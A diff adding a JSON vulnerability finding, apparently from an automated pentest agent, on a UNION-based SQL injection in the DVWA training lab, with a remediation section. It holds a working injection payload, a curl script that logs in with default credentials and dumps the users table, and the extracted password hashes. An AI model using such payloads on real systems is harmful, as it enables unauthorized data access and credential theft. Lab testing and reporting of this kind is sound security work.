@@ -1,0 +1,43 @@
+[
+  {
+    "id": "vuln-0001",
+    "title": "SQL Injection in DVWA SQL Injection page (id parameter)",
+    "severity": "medium",
+    "timestamp": "2026-12-11 08:41:57 UTC",
+    "description": "The `id` GET parameter of the DVWA SQL Injection page (`/vulnerabilities/sqli/`) is concatenated directly into a SQL query without parameterization or escaping at security level Low, allowing an authenticated attacker to inject arbitrary SQL and extract the entire `users` table, including usernames and MD5 password hashes.",
+    "impact": "An authenticated DVWA user can read every row of the `users` table, obtaining all usernames and password hashes (MD5) for offline cracking, and can manipulate the query (UNION/boolean/time-based) for further database enumeration. Demonstrated: full extraction of 5 user records with password hashes in a single request.",
+    "target": "http://host.docker.internal:4280",
+    "technical_analysis": "At security level Low, DVWA's SQL Injection module builds its query by direct string concatenation of the `id` GET parameter:\n\n```php\n$query  = \"SELECT first_name, last_name FROM users WHERE user_id = '$id';\";\n```\n\nThere is no parameterization, no escaping (e.g. mysqli_real_escape_string), and no integer validation of `id`. Submitting `1' UNION SELECT user, password FROM users#` closes the `'$id'` literal, appends a UNION SELECT that pulls the `user` and `password` columns from the same `users` table, and comments out the trailing quote with `#`. The two selected columns land in the `first_name` / `last_name` output positions, so the response renders every username and password hash as if they were query results — a classic UNION-based extraction.",
+    "poc_description": "1. Establish an authenticated session: GET /login.php, extract the `user_token` anti-CSRF token, then POST username=admin, password=password, Login=Login, user_token to /login.php with the PHPSESSID cookie.\n2. Set DVWA security to Low: GET /security.php with the session cookie, extract its `user_token`, then POST security=low, seclev_submit=Submit, user_token to /security.php. Verify the page reports \"Security level is currently: low\".\n3. Baseline: GET /vulnerabilities/sqli/?id=1&Submit=Submit — returns HTTP 200 with one row (ID: 1, First name: admin, Surname: admin).\n4. Exploit: GET /vulnerabilities/sqli/?id=1%27%20UNION%20SELECT%20user%2C%20password%20FROM%20users%23&Submit=Submit — returns HTTP 200 with multiple rows listing every username (admin, gordonb, 1337, pablo, smithy) and their MD5 password hashes, proving extraction of the entire users table.",
+    "poc_script_code": "```bash\n# 1. Login (token + session cookie)\nTOKEN=$(curl -s -c /tmp/jar http://host.docker.internal:4280/login.php | \\\n  grep -oP \"user_token' value='\\K[a-f0-9]+\")\ncurl -s -b /tmp/jar -c /tmp/jar \\\n  -d \"username=admin&password=password&Login=Login&user_token=$TOKEN\" \\\n  http://host.docker.internal:4280/login.php\n\n# 2. Set security level to low\nSTOKEN=$(curl -s -b /tmp/jar -c /tmp/jar \\\n  http://host.docker.internal:4280/security.php | \\\n  grep -oP \"user_token' value='\\K[a-f0-9]+\")\ncurl -s -b /tmp/jar -c /tmp/jar \\\n  -d \"security=low&seclev_submit=Submit&user_token=$STOKEN\" \\\n  http://host.docker.internal:4280/security.php\n\n# 3. Baseline request (one row: admin)\ncurl -s -b /tmp/jar \\\n  \"http://host.docker.internal:4280/vulnerabilities/sqli/?id=1&Submit=Submit\"\n\n# 4. Exploit — payload: 1' UNION SELECT user, password FROM users#\ncurl -s -b /tmp/jar \\\n  \"http://host.docker.internal:4280/vulnerabilities/sqli/?id=1%27%20UNION%20SELECT%20user%2C%20password%20FROM%20users%23&Submit=Submit\"\n```",
+    "remediation_steps": "Use parameterized queries (prepared statements) with PDO or mysqli bound parameters so user input is never interpolated into SQL text; validate the `id` parameter as an integer (e.g. cast or intval check) before use; run the application's database user with least privilege (no FILE, no access to unrelated tables); and store passwords with a modern adaptive hash (bcrypt/argon2) instead of unsalted MD5.",
+    "evidence": "Baseline request (`id=1`) returned HTTP 200 with a single row:\n\n```html\nID: 1\nFirst name: admin\nSurname: admin\n```\n\nExploit request (payload `1' UNION SELECT user, password FROM users#`) returned HTTP 200 with the full users table (usernames in the First name column, MD5 password hashes in the Surname column):\n\n```html\nFirst name: admin\nSurname: admin\nFirst name: admin\nSurname: 5f4dcc3b5aa765d61d8327deb882cf99\nFirst name: gordonb\nSurname: e99a18c428cb38d5f260853678922e03\nFirst name: 1337\nSurname: 8d3533d75ae2c3966d7e0d4fcc69216b\nFirst name: pablo\nSurname: 0d107d09f5bbe40cade3de5c71e9e9b7\nFirst name: smithy\nSurname: 5f4dcc3b5aa765d61d8327deb882cf99\n```\n\nThe hashes 5f4dcc3b5aa765d61d8327deb882cf99 and e99a18c428cb38d5f260853678922e03 are the well-known MD5 digests of \"password\" and \"abc123\" respectively, confirming live database output rather than static page content. Captured proxy exchanges: baseline request id 16, exploit request id 17.",
+    "assumptions": "Valid DVWA credentials for any authenticated user (admin/password used here); DVWA security level set to Low.",
+    "counterevidence": "The page requires an authenticated session — unauthenticated requests to /vulnerabilities/sqli/ redirect to the login page, so the attack is not reachable pre-auth. The target is also a deliberately vulnerable training lab, so the flaw is intentional by design. However, no input validation, escaping, parameterization, or WAF exists on the `id` parameter at security level Low — the UNION-based payload executed verbatim and returned users-table data, so no control neutralizes the finding at this level.",
+    "confidence": "high",
+    "confidence_rationale": "Live PoC executed against the target with HTTP 200 responses captured by the proxy; baseline (id=1, one row) and exploit (UNION SELECT, six rows with password hashes) requests differ only in the payload, and both request ids were captured.",
+    "severity_change_conditions": "If the SQLi module were reachable without authentication, or the injection also allowed writes (e.g. INTO OUTFILE or UPDATE via stacked queries), severity would rise; running at security level Medium+ (where id is escaped/validated) or Impossible (parameterized) would eliminate the finding.",
+    "fix_effort": "low",
+    "cvss": 6.5,
+    "cvss_breakdown": {
+      "attack_complexity": "L",
+      "attack_vector": "N",
+      "availability": "N",
+      "confidentiality": "H",
+      "integrity": "N",
+      "privileges_required": "L",
+      "scope": "U",
+      "user_interaction": "N"
+    },
+    "endpoint": "/vulnerabilities/sqli/",
+    "method": "GET",
+    "cwe": "CWE-89",
+    "http_exchange_ids": [
+      "16",
+      "17"
+    ],
+    "finding_class": "dynamic",
+    "agent_id": "403e516f",
+    "agent_name": "SQLi Validation & Reporting Agent (DVWA)"
+  }
+]
